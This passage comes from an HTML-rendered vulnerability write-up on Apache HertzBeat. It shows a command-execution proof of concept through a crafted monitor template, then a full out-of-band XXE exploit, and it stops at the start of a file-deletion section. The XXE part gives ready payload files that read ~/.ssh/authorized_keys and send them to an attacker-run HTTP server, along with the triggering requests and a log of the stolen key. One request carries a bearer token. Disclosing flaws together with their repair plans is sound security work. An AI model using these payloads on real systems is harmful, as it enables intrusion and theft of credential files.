OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>4594<br><br><span class="language-dns">&#123;<span class="hljs-string">&quot;define&quot;</span>:<span class="hljs-string">&quot;# Licensed to the Apache Software Foundation (ASF) under one or more<span class="hljs-char escape_">\n</span># contributor license agreements.  See the NOTICE file distributed with<span class="hljs-char escape_">\n</span># this work for additional information regarding copyright ownership.<span class="hljs-char escape_">\n</span># The ASF licenses this file to You under the Apache License, Version 2.0<span class="hljs-char escape_">\n</span># (the <span class="hljs-char escape_">\&quot;</span>License<span class="hljs-char escape_">\&quot;</span>); you may not use this file except in compliance with<span class="hljs-char escape_">\n</span># the License.  You may obtain a copy of the License at<span class="hljs-char escape_">\n</span>#<span class="hljs-char escape_">\n</span>#     http://www.apache.org/licenses/LICENSE-2.0<span class="hljs-char escape_">\n</span>#<span class="hljs-char escape_">\n</span># Unless required by applicable law or agreed to in writing, software<span class="hljs-char escape_">\n</span># distributed under the License is distributed on an <span class="hljs-char escape_">\&quot;</span>AS IS<span class="hljs-char escape_">\&quot;</span> BASIS,<span class="hljs-char escape_">\n</span># WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.<span class="hljs-char escape_">\n</span># See the License for the specific language governing permissions and<span class="hljs-char escape_">\n</span># limitations under the License.<span class="hljs-char escape_">\n</span><span class="hljs-char escape_">\n</span># The monitoring type category：service-application service monitoring db-database monitoring custom-custom monitoring os-operating system monitoring<span class="hljs-char escape_">\n</span>category: os<span class="hljs-char escape_">\n</span># The monitoring type eg: linux windows tomcat mysql aws...<span class="hljs-char escape_">\n</span>app: exp<span class="hljs-char escape_">\n</span># The monitoring i18n name<span class="hljs-char escape_">\n</span>name:<span class="hljs-char escape_">\n</span>  zh-CN: exp<span class="hljs-char escape_">\n</span>  en-US: exp<span class="hljs-char escape_">\n</span># The description and help of this monitoring type<span class="hljs-char escape_">\n</span>help:<span class="hljs-char escape_">\n</span>  zh-CN: Hertzbeat 使用采集器作为 agent 直接运行 &lt;a class=&#x27;help_module_content&#x27; href=&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;&gt; Shell 命令 &lt;/a&gt; 对 Linux 操作系统的通用性能指标 (系统信息、CPU、内存、磁盘、网卡、文件系统、TOP资源进程等) 进行采集监控。&lt;br&gt;您可以点击“&lt;i&gt;新建 Linux Script&lt;/i&gt;”进行添加。或者选择“&lt;i&gt;更多操作&lt;/i&gt;”，导入已有配置。<span class="hljs-char escape_">\n</span>  en-US: Hertzbeat uses a collector as an agent to directly execute &lt;a class=&#x27;help_module_content&#x27; href=&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;&gt; Shell commands &lt;/a&gt; to collect and monitor general performance metrics of the Linux operating system (system information, CPU, memory, disk, network card, file system, TOP resource processes, etc.).&lt;br&gt;You can click “&lt;i&gt;Create New Linux Script&lt;/i&gt;” to add it. Or select “&lt;i&gt;More Actions&lt;/i&gt;” to import an existing configuration.<span class="hljs-char escape_">\n</span>  zh-TW: Hertzbeat 使用采集器作為 agent 直接運行 &lt;a class=&#x27;help_module_content&#x27; href=&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;&gt; Shell 命令 &lt;/a&gt; 對 Linux 操作系統的通用性能指標 (系統信息、CPU、內存、磁盤、網卡、文件系統、TOP資源進程等) 進行採集監控。&lt;br&gt;您可以點擊“&lt;i&gt;新建 Linux Script&lt;/i&gt;”進行添加。或者選擇“&lt;i&gt;更多操作&lt;/i&gt;”，導入已有配置。<span class="hljs-char escape_">\n</span>helpLink:<span class="hljs-char escape_">\n</span>  zh-CN: https://hertzbeat.apache.org/zh-cn/docs/help/linux_script<span class="hljs-char escape_">\n</span>  en-US: https://hertzbeat.apache.org/docs/help/linux_script<span class="hljs-char escape_">\n</span># Input params define for monitoring(render web ui by the definition)<span class="hljs-char escape_">\n</span>params:<span class="hljs-char escape_">\n</span>  # field-param field key<span class="hljs-char escape_">\n</span>  - field: host<span class="hljs-char escape_">\n</span>    # name-param field display i18n name<span class="hljs-char escape_">\n</span>    name:<span class="hljs-char escape_">\n</span>      zh-CN: 目标Host<span class="hljs-char escape_">\n</span>      en-US: Target Host<span class="hljs-char escape_">\n</span>    # type-param field type(most mapping the html input type)<span class="hljs-char escape_">\n</span>    type: host<span class="hljs-char escape_">\n</span>    # required-true or false<span class="hljs-char escape_">\n</span>    required: true<span class="hljs-char escape_">\n</span># collect metrics config list<span class="hljs-char escape_">\n</span>metrics:<span class="hljs-char escape_">\n</span>  # metrics - basic, inner monitoring metrics (responseTime - response time)<span class="hljs-char escape_">\n</span>  - name: basic<span class="hljs-char escape_">\n</span>    i18n:<span class="hljs-char escape_">\n</span>      zh-CN: 系统基本信息<span class="hljs-char escape_">\n</span>      en-US: Basic Info<span class="hljs-char escape_">\n</span>    # metrics scheduling priority(0-&gt;127)-&gt;(high-&gt;low), metrics with the same priority will be scheduled in parallel<span class="hljs-char escape_">\n</span>    # priority 0&#x27;s metrics is availability metrics, it will be scheduled first, only availability metrics collect success will the scheduling continue<span class="hljs-char escape_">\n</span>    priority: 0<span class="hljs-char escape_">\n</span>    # collect metrics content<span class="hljs-char escape_">\n</span>    fields:<span class="hljs-char escape_">\n</span>      # field-metric name, type-metric type(0-number,1-string), unit-metric unit(&#x27;%&#x27;,&#x27;ms&#x27;,&#x27;MB&#x27;), label-whether it is a metrics label field<span class="hljs-char escape_">\n</span>      - field: hostname<span class="hljs-char escape_">\n</span>        type: 1<span class="hljs-char escape_">\n</span>        label: true<span class="hljs-char escape_">\n</span>        i18n:<span class="hljs-char escape_">\n</span>          zh-CN: 主机名称<span class="hljs-char escape_">\n</span>          en-US: Host Name<span class="hljs-char escape_">\n</span>      - field: version<span class="hljs-char escape_">\n</span>        type: 1<span class="hljs-char escape_">\n</span>        i18n:<span class="hljs-char escape_">\n</span>          zh-CN: 操作系统版本<span class="hljs-char escape_">\n</span>          en-US: System Version<span class="hljs-char escape_">\n</span>      - field: uptime<span class="hljs-char escape_">\n</span>        type: 1<span class="hljs-char escape_">\n</span>        i18n:<span class="hljs-char escape_">\n</span>          zh-CN: 启动时间<span class="hljs-char escape_">\n</span>          en-US: Uptime<span class="hljs-char escape_">\n</span>    # the protocol used for monitoring, eg: sql, ssh, http, telnet, wmi, snmp, sdk<span class="hljs-char escape_">\n</span>    protocol: script<span class="hljs-char escape_">\n</span>    # the config content when protocol is ssh<span class="hljs-char escape_">\n</span>    script:<span class="hljs-char escape_">\n</span>      # script tool<span class="hljs-char escape_">\n</span>      scriptTool: bash<span class="hljs-char escape_">\n</span>      # OS charset<span class="hljs-char escape_">\n</span>      charset: UTF-8<span class="hljs-char escape_">\n</span>      # script working directory<span class="hljs-char escape_">\n</span>      workDirectory: /usr/bin<span class="hljs-char escape_">\n</span>      # collect script<span class="hljs-char escape_">\n</span>      scriptCommand: open -a calculator <span class="hljs-char escape_">\n</span>      # response data parse type: oneRow, multiRow<span class="hljs-char escape_">\n</span>      parseType: multiRow<span class="hljs-char escape_">\n</span><span class="hljs-char escape_">\n</span>  &quot;</span>&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p><strong>&#x2F;monitors&#x2F;new?app&#x3D;exp</strong></p>
+<p>Then bind this template</p>
+<p>Fill in the corresponding parameters and click Test, and the computer pops up.</p>
+<p>Corresponding data packet</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/monitor/detect</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>127.0.0.1:1157<br><span class="hljs-attribute">sec-ch-ua-platform</span><span class="hljs-punctuation">: </span>&quot;macOS&quot;<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36<br><span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>_ga=GA1.1.419040349.1732882666; _ga_13PPZZ7P4Y=GS1.1.1732884546.2.1.1732888303.0.0.0<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157/monitors/new?app=exp<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br, zstd<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157<br><span class="hljs-attribute">sec-ch-ua</span><span class="hljs-punctuation">: </span>&quot;Google Chrome&quot;;v=&quot;131&quot;, &quot;Chromium&quot;;v=&quot;131&quot;, &quot;Not_A Brand&quot;;v=&quot;24&quot;<br><span class="hljs-attribute">Sec-Fetch-Site</span><span class="hljs-punctuation">: </span>same-origin<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Sec-Fetch-Mode</span><span class="hljs-punctuation">: </span>cors<br><span class="hljs-attribute">Sec-Fetch-Dest</span><span class="hljs-punctuation">: </span>empty<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>Bearer eyJhbGciOiJIUzUxMiIsInppcCI6IkRFRiJ9.eJwtjEkKwzAQBP8yZw9osazlK8EH2ZkQZZGDRgqBkL9HBh-ruqkv3GqCAFbLVVE06I0TOC5aoItC42Q7SzMpG1cYgNvSz_H8TLlTYu7ErVAmZqzbnTIylTeVfY0VgrRaOeeddQPQ53UIr8ddFLoU4iuEWhp13B7Ug6ejP__-hUYtxA.O2nZ8xl7hW-tFOsdGH-z9YvD07q0W4rmoY9XvaksJjY42KiGtP9ogivIvSeFUZ0Hag0LsdKeOYBWG1ZDMceh3Q<br><span class="hljs-attribute">sec-ch-ua-mobile</span><span class="hljs-punctuation">: </span>?0<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>190<br><br><span class="language-elixir">&#123;<span class="hljs-string">&quot;detected&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;monitor&quot;</span><span class="hljs-symbol">:</span>&#123;<span class="hljs-string">&quot;intervals&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">60</span>,<span class="hljs-string">&quot;tags&quot;</span><span class="hljs-symbol">:[]</span>,<span class="hljs-string">&quot;app&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;exp&quot;</span></span>,<span class="hljs-string">&quot;host&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;127.0.0.1&quot;</span></span>,<span class="hljs-string">&quot;name&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;exp&quot;</span></span>&#125;,<span class="hljs-string">&quot;collector&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;&quot;</span></span>,<span class="hljs-string">&quot;params&quot;</span><span class="hljs-symbol">:</span>[&#123;<span class="hljs-string">&quot;display&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;field&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;host&quot;</span></span>,<span class="hljs-string">&quot;type&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;127.0.0.1&quot;</span></span>&#125;]&#125;</span><br></code></pre></td></tr></table></figure>
+
+<h4 id="Repair-plan-1"><a href="#Repair-plan-1" class="headerlink" title="Repair plan"></a>Repair plan</h4><p>scriptProtocol.getScriptCommand() After getting the command, filter dangerous commands or enable whitelist。</p>
+<h3 id="0x03-xxe"><a href="#0x03-xxe" class="headerlink" title="0x03 xxe"></a>0x03 xxe</h3><h4 id="analyze-2"><a href="#analyze-2" class="headerlink" title="analyze"></a>analyze</h4><p>org.apache.hertzbeat.collector.collect.http.HttpCollectImpl#collect</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">collect</span><span class="hljs-params">(CollectRep.MetricsData.Builder builder,</span><br><span class="hljs-params">                    <span class="hljs-type">long</span> monitorId, String app, Metrics metrics)</span> &#123;<br>    <span class="hljs-type">long</span> <span class="hljs-variable">startTime</span> <span class="hljs-operator">=</span> System.currentTimeMillis();<br><br>    <span class="hljs-type">HttpProtocol</span> <span class="hljs-variable">httpProtocol</span> <span class="hljs-operator">=</span> metrics.getHttp();<br>    <span class="hljs-type">String</span> <span class="hljs-variable">url</span> <span class="hljs-operator">=</span> httpProtocol.getUrl();<br>    <span class="hljs-keyword">if</span> (!StringUtils.hasText(url) || !url.startsWith(RIGHT_DASH)) &#123;<br>        httpProtocol.setUrl(StringUtils.hasText(url) ? RIGHT_DASH + url.trim() : RIGHT_DASH);<br>    &#125;<br>    <span class="hljs-keyword">if</span> (CollectionUtils.isEmpty(httpProtocol.getSuccessCodes())) &#123;<br>        httpProtocol.setSuccessCodes(List.of(HttpStatus.SC_OK + <span class="hljs-string">&quot;&quot;</span>));<br>    &#125;<br><br>    <span class="hljs-type">HttpContext</span> <span class="hljs-variable">httpContext</span> <span class="hljs-operator">=</span> createHttpContext(metrics.getHttp());<br>    <span class="hljs-type">HttpUriRequest</span> <span class="hljs-variable">request</span> <span class="hljs-operator">=</span> createHttpRequest(metrics.getHttp());<br>    .....<br>        <span class="hljs-type">String</span> <span class="hljs-variable">parseType</span> <span class="hljs-operator">=</span> metrics.getHttp().getParseType();<br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-keyword">switch</span> (parseType) &#123;<br>                <span class="hljs-keyword">case</span> DispatchConstants.PARSE_JSON_PATH -&gt;<br>                      ......<br>                <span class="hljs-keyword">case</span> DispatchConstants.PARSE_SITE_MAP -&gt;<br>                        parseResponseBySiteMap(resp, metrics.getAliasFields(), builder);<br>                <span class="hljs-keyword">default</span> -&gt;<br>                      .....<br>            &#125;<br></code></pre></td></tr></table></figure>
+
+<p>You can see that it will get ParseType from getParseType, and then select the corresponding implementation according to getParseType. Here we choose PARSE_SITE_MAP and continue to update parseResponseBySiteMap。</p>
+<p>org.apache.hertzbeat.collector.collect.http.HttpCollectImpl#parseResponseBySiteMap</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">parseResponseBySiteMap</span><span class="hljs-params">(String resp, List&lt;String&gt; aliasFields,</span><br><span class="hljs-params">                                    CollectRep.MetricsData.Builder builder)</span> &#123;<br>    <span class="hljs-type">List</span>&lt;String&gt; <span class="hljs-variable">siteUrls</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">LinkedList</span>&lt;&gt;();<br>    <span class="hljs-type">boolean</span> <span class="hljs-variable">isXmlFormat</span> <span class="hljs-operator">=</span> <span class="hljs-literal">true</span>;<br>    <span class="hljs-keyword">try</span> &#123;<br>        <span class="hljs-type">DocumentBuilderFactory</span> <span class="hljs-variable">dbf</span> <span class="hljs-operator">=</span> DocumentBuilderFactory.newInstance();<br>        <span class="hljs-type">DocumentBuilder</span> <span class="hljs-variable">db</span> <span class="hljs-operator">=</span> dbf.newDocumentBuilder();<br>        <span class="hljs-type">Document</span> <span class="hljs-variable">document</span> <span class="hljs-operator">=</span> db.parse(<span class="hljs-keyword">new</span> <span class="hljs-title class_">ByteArrayInputStream</span>(resp.getBytes(StandardCharsets.UTF_8)));<br>        <span class="hljs-type">NodeList</span> <span class="hljs-variable">urlList</span> <span class="hljs-operator">=</span> document.getElementsByTagName(<span class="hljs-string">&quot;url&quot;</span>);<br></code></pre></td></tr></table></figure>
+
+<p>It can be seen that it reads the return stream of the data packet from resp and then performs XML parsing. Here, ocumentBuilderFactory.newInstance() is used without filtering, which can lead to xxe vulnerability.</p>
+<h4 id="Reproduction-2"><a href="#Reproduction-2" class="headerlink" title="Reproduction"></a>Reproduction</h4><p>This function point has no echo, so use oob out-of-band, prepare xmlpoc.xml, ext.dtd, and then use python to start an http service on port 8080.</p>
+<p>xmlpoc.xml</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs xml"><span class="hljs-meta">&lt;?xml version=<span class="hljs-string">&quot;1.0&quot;</span> encoding=<span class="hljs-string">&quot;UTF-8&quot;</span>?&gt;</span><span class="hljs-meta">&lt;!DOCTYPE <span class="hljs-keyword">xmlrootname</span> [<span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">aaa</span> <span class="hljs-keyword">SYSTEM</span> <span class="hljs-string">&quot;http://10.0.0.67:8080/ext.dtd&quot;</span>&gt;</span>%aaa;%ccc;%ddd;]&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>ext.dtd</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs xml"><span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">bbb</span> <span class="hljs-keyword">SYSTEM</span> <span class="hljs-string">&quot;file:///Users/snake/.ssh/authorized_keys&quot;</span>&gt;</span><span class="hljs-meta">&lt;!ENTITY % <span class="hljs-keyword">ccc</span> <span class="hljs-string">&quot;&lt;!ENTITY &amp;#37; ddd SYSTEM &#x27;http://10.0.0.67:8080/?a=%bbb;&#x27;&gt;&quot;</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>The front-end interface corresponding to PARSE_SITE_MAP is <strong>monitors&#x2F;new?app&#x3D;fullsite</strong>。</p>
+<p>Corresponding data packets</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/monitor/detect</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>127.0.0.1:1157<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">sec-ch-ua-mobile</span><span class="hljs-punctuation">: </span>?0<br><span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>_ga=GA1.1.419040349.1732882666; _ga_13PPZZ7P4Y=GS1.1.1732897322.4.1.1732899096.0.0.0<br><span class="hljs-attribute">sec-ch-ua-platform</span><span class="hljs-punctuation">: </span>&quot;macOS&quot;<br><span class="hljs-attribute">Sec-Fetch-Mode</span><span class="hljs-punctuation">: </span>cors<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36<br><span class="hljs-attribute">Sec-Fetch-Site</span><span class="hljs-punctuation">: </span>same-origin<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br, zstd<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157/monitors/new?app=fullsite<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>your jwt<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157<br><span class="hljs-attribute">sec-ch-ua</span><span class="hljs-punctuation">: </span>&quot;Google Chrome&quot;;v=&quot;131&quot;, &quot;Chromium&quot;;v=&quot;131&quot;, &quot;Not_A Brand&quot;;v=&quot;24&quot;<br><span class="hljs-attribute">Sec-Fetch-Dest</span><span class="hljs-punctuation">: </span>empty<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>398<br><br><span class="language-elixir">&#123;<span class="hljs-string">&quot;detected&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;monitor&quot;</span><span class="hljs-symbol">:</span>&#123;<span class="hljs-string">&quot;intervals&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">60</span>,<span class="hljs-string">&quot;tags&quot;</span><span class="hljs-symbol">:[]</span>,<span class="hljs-string">&quot;app&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;fullsite&quot;</span></span>,<span class="hljs-string">&quot;host&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;ip&quot;</span></span>,<span class="hljs-string">&quot;name&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;xmlexp&quot;</span></span>&#125;,<span class="hljs-string">&quot;collector&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;&quot;</span></span>,<span class="hljs-string">&quot;params&quot;</span><span class="hljs-symbol">:</span>[&#123;<span class="hljs-string">&quot;display&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;field&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;host&quot;</span></span>,<span class="hljs-string">&quot;type&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;10.0.0.67&quot;</span></span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;field&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;port&quot;</span></span>,<span class="hljs-string">&quot;type&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">8088</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;field&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;sitemap&quot;</span></span>,<span class="hljs-string">&quot;type&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;/xmlpoc.xml&quot;</span></span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span><span class="hljs-symbol">:true</span>,<span class="hljs-string">&quot;field&quot;</span><span class="hljs-symbol">:<span class="hljs-string">&quot;ssl&quot;</span></span>,<span class="hljs-string">&quot;type&quot;</span><span class="hljs-symbol">:</span><span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span><span class="hljs-symbol">:false</span>&#125;]&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p>Fill in the corresponding host, task name, port, site map, and click the test link，Get ssh content</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs http">10.0.0.67 - - [30/Nov/2024 01:28:55] &quot;GET /ext.dtd HTTP/1.1&quot; 200 -<br>10.0.0.67 - - [30/Nov/2024 01:28:55] &quot;GET /?a=ssh-rsa%20AAAAB3NzaC1yc2EAAAADAQABAAABgQDiNXJ8YwRx/qzIptHkokQc1Pne19aRLx5CXBXyEyucMUgo2S5L9fNjn63cwFHQdhjie/yQnYH21VtthndvcXH8lt+BzYf/jTP4EM5wInA/gcP9/xkA+BpjFvrwDeI2U/Oy2tXjXUXgvVyayej5F/E7yt8pTXxbFKmATeK7eed8YCzEH9KLT6d8bNPmaqfnts5v8a2qMvsoOvOX+ikMu9W/k/6fwpZHUtwRdq9JQQu8c7d9RQGLp5W/mXaDbf02Acx5j9W8GVaecIsW9J1R0xQ/eArmigroX5RX/XoIWCnj42wA9MsGOnbPwfiaazUmPALCAGUaoQyFThmsYgAmPafb3noDQFKOje3PkkfpouK2UUfrARlR2lS39LrmNfYZwAge9XjvX8EHkeGkvrwKhZ4yXglcQfhxs1xTWw82qJq7dhmEiwQsP2kHfZCxFhfM+3yt4haoUqxvCzpgyhSlvY4kZa4EzOfEJHPGtLqpl9q1dZHtzdihbkacLA1pymazyOU=%20snake@snakedeMac-mini HTTP/1.1&quot; 200 -<br></code></pre></td></tr></table></figure>
+
+<h4 id="Repair-plan-2"><a href="#Repair-plan-2" class="headerlink" title="Repair plan"></a>Repair plan</h4><figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">DocumentBuilderFactory</span> <span class="hljs-variable">dbf</span> <span class="hljs-operator">=</span> DocumentBuilderFactory.newInstance();<br>dbf.setFeature(<span class="hljs-string">&quot;http://apache.org/xml/features/disallow-doctype-decl&quot;</span>, <span class="hljs-literal">true</span>);<br>dbf.setFeature(<span class="hljs-string">&quot;http://xml.org/sax/features/external-general-entities&quot;</span>, <span class="hljs-literal">false</span>);<br>dbf.setFeature(<span class="hljs-string">&quot;http://xml.org/sax/features/external-parameter-entities&quot;</span>, <span class="hljs-literal">false</span>);<br></code></pre></td></tr></table></figure>
+
+<h3 id="任意文件删除"><a href="#任意文件删除" class="headerlink" title="任意文件删除"></a>任意文件删除</h3><p>org.apache.hertzbeat.manager.service.impl.PluginServiceImpl#savePlugin</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">savePlugin</span><span class="hljs-params">(PluginUpload pluginUpload)</span> &#123;<br>    <span class="hljs-type">String</span> <span class="hljs-variable">jarPath</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">File</span>(<span class="hljs-built_in">this</span>.getClass().getProtectionDomain().getCodeSource().getLocation().getPath()).getAbsolutePath();<br>    <span class="hljs-type">Path</span> <span class="hljs-variable">extLibPath</span> <span class="hljs-operator">=</span> Paths.get(<span class="hljs-keyword">new</span> <span class="hljs-title class_">File</span>(jarPath).getParent(), <span class="hljs-string">&quot;plugin-lib&quot;</span>);<br>    <span class="hljs-type">File</span> <span class="hljs-variable">extLibDir</span> <span class="hljs-operator">=</span> extLibPath.toFile();<br><br>    <span class="hljs-type">String</span> <span class="hljs-variable">fileName</span> <span class="hljs-operator">=</span> pluginUpload.getJarFile().getOriginalFilename();<br>    <span class="hljs-keyword">if</span> (fileName == <span class="hljs-literal">null</span>) &#123;<br>        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">CommonException</span>(<span class="hljs-string">&quot;Failed to upload plugin&quot;</span>);<br>    &#125;<br>    fileName = UUID.randomUUID().toString().replace(<span class="hljs-string">&quot;-&quot;</span>, <span class="hljs-string">&quot;&quot;</span>) + <span class="hljs-string">&quot;_&quot;</span> + fileName;<br>    <span class="hljs-type">File</span> <span 